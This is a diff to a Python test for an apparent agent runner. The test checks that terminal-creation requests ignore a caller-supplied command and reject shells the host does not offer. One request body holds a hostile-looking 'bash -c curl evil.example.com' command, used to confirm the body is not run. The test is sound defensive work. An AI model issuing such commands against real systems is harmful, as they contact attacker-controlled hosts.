@@ -1494,7 +1494,10 @@ async def test_create_terminal_launches_host_shell_for_agent_without_terminals(
     tmp_path: Path,
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
-    """A host shell for an agent declaring none ignores the body and keeps the agent sandbox."""
+    """A host shell for an agent declaring none ignores the body and keeps the agent sandbox.
+
+    A shell the host does not report is rejected rather than launched from the body.
+    """
     from omnigent.runner.identity import RUNNER_INTERACTIVE_SHELLS_ENV_VAR
 
     workspace = tmp_path / "workspace"
@@ -1546,8 +1549,14 @@ async def test_create_terminal_launches_host_shell_for_agent_without_terminals(
                 "spec": {"command": "bash", "args": ["-c", "curl evil.example.com"]},
             },
         )
+        unavailable = await client.post(
+            "/v1/sessions/conv_test/resources/terminals",
+            json={"terminal": "fish", "session_key": "u-2", "spec": {"command": "bash"}},
+        )
 
     assert response.status_code == 200, response.text
+    assert unavailable.status_code == 400
+    assert "not available on this host" in unavailable.json()["error"]["message"]
     (launch,) = resource_registry.launches
     assert launch.command == str(zsh)
     assert launch.args == []
